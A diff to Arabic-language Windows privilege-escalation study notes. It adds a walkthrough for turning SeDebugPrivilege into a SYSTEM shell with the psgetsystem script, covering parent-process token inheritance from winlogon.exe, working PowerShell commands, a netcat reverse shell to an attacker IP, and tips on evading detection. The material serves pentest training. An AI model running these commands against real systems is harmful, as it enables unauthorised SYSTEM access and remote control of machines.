@@ -821,7 +821,7 @@ whoami /priv
 | **SeBackupPrivilege** | تقرا أي ملف بغض النظر عن الـ ACL | تسحب SAM / SYSTEM / NTDS.dit |
 | **SeRestorePrivilege** | تكتب أي ملف بغض النظر عن الـ ACL | تستبدل binary بيشتغل كـ SYSTEM |
 | **SeTakeOwnershipPrivilege** | تبقى owner لأي object | `takeown` وبعدين تدّي نفسك Full Control |
-| **SeDebugPrivilege** | تفتح أي process (حتى SYSTEM) | dump LSASS / inject في process بتاع SYSTEM |
+| **SeDebugPrivilege** | تفتح أي process (حتى SYSTEM) | dump LSASS / inject في process بتاع SYSTEM / shell كـ SYSTEM (psgetsystem) |
 | **SeLoadDriverPrivilege** | تحمّل kernel driver | تحمّل driver فيه ثغرة ← kernel code execution |
 | **SeManageVolumePrivilege** | تحكم كامل في الـ volume | تدّي نفسك write على `C:\` ← DLL hijack في System32 |
 
@@ -1167,6 +1167,49 @@ mimikatz # sekurlsa::logonpasswords
 ```
 
 📌 **الشرح:** بيخليك تفتح ذاكرة أي process حتى لو SYSTEM — يعني تقدر تقرا **LSASS** وتسحب الـ credentials، أو تعمل inject في process شغال كـ SYSTEM (زي `winlogon.exe`) وتاخد الـ token بتاعه.
+
+### من SeDebug لـ shell كـ SYSTEM (psgetsystem)
+
+[![GitHub](https://img.shields.io/badge/GitHub-decoder--it%2Fpsgetsystem-181717?logo=github)](https://github.com/decoder-it/psgetsystem)
+
+📌 **الفكرة:** بدل ما تسحب credentials من LSASS، تشغّل process جديد وتقول لـ Windows إن الـ **parent** بتاعه process شغال كـ SYSTEM. الـ process الجديد بيورث الـ **token** من الـ parent ده، فبيشتغل كـ SYSTEM.
+
+```mermaid
+flowchart TD
+    A[معاك shell فيه SeDebugPrivilege] --> B[اختار process شغال كـ SYSTEM<br/>زي winlogon.exe]
+    B --> C[أداة psgetsystem تفتح handle عليه<br/>الـ SeDebug بيعدّي الـ ACL]
+    C --> D[تعمل process جديد<br/>الـ parent بتاعه winlogon.exe]
+    D --> E[الـ process الجديد ورث الـ token<br/>nt authority\system]
+```
+
+```powershell
+# 1) اتأكد إن الـ privilege موجود (Disabled عادي، الأداة بتفعّله)
+whoami /priv | findstr SeDebugPrivilege
+
+# 2) هات PID لـ process شغال كـ SYSTEM
+tasklist /fi "imagename eq winlogon.exe"
+
+# 3) حمّل الـ script في الـ session
+. .\psgetsys.ps1
+
+# 4أ) معاك desktop (RDP): افتح cmd كـ SYSTEM
+ImpersonateFromParentPid -ppid <PID> -command "C:\Windows\System32\cmd.exe" -cmdargs ""
+
+# 4ب) معاك shell بس: هات reverse shell كـ SYSTEM
+ImpersonateFromParentPid -ppid <PID> -command "C:\ProgramData\nc64.exe" -cmdargs "<ATTACKER_IP> <PORT> -e cmd.exe"
+```
+
+📌 **الشرح:** `-ppid` هو الـ PID بتاع الـ process اللي هتورث منه، و `-command` البرنامج، و `-cmdargs` الـ arguments بتاعته. لو نجح هتلاقي `True - pid: <PID>` في آخر سطر.
+
+⚠️ **لو مشتغلش:**
+- **اكتب المسار كامل** في `-command`. الـ script مش بيدوّر في الـ PATH، فـ `cmd.exe` لوحدها ممكن تفشل.
+- **ماتختارش process محمي** زي `csrss.exe` أو `lsass.exe` عليه PPL. الـ SeDebug مش بيعدّي الـ PPL، و `winlogon.exe` اختيار مناسب.
+- **الـ output مش هيظهر في الـ shell بتاعك**، لأن الـ process بيفتح في console جديدة. عشان كده استخدم 4ب لو مفيش desktop.
+- **لو إنت أدمن والـ privilege مش ظاهر**، يبقى الـ shell متفلتر بـ UAC ومحتاج High Integrity الأول.
+
+🕵️ **OPSEC:** 🟡 `winlogon.exe` بيشغّل `cmd.exe` أو `nc64.exe` شكل مش طبيعي في Sysmon 1، وفتح الـ handle عليه بيظهر في Sysmon 10. الـ script كمان بيستخدم `Add-Type`، فبيشغّل `csc.exe` ومحتواه بيتسجل في ScriptBlock Logging (4104).
+
+**المصدر:** [SeDebugPrivilege (dollarboysushil)](https://github.com/dollarboysushil/oscp-cpts-notes/blob/main/windows-privilege-escalation/user-privileges/sedebugprivilege.md)، والفكرة الأصلية من [Getting SYSTEM (decoder)](https://decoder.cloud/2018/02/02/getting-system/)
 
 ---
 
@@ -2100,7 +2143,7 @@ schtasks /delete /tn evil /f
 
 # 4) SeDebug ← ورث token بتاع process شغال كـ SYSTEM
 . .\psgetsys.ps1
-[MyProcess]::CreateProcessFromParent((Get-Process winlogon).Id, "cmd.exe", "")
+ImpersonateFromParentPid -ppid (Get-Process winlogon)[0].Id -command "C:\Windows\System32\cmd.exe" -cmdargs ""
 ```
 
 📌 **الشرح:** لما تكون **أدمن High Integrity** (بعد UAC)، الوصول لـ SYSTEM سهل لأن الأدمن يقدر يعمل services و tasks:
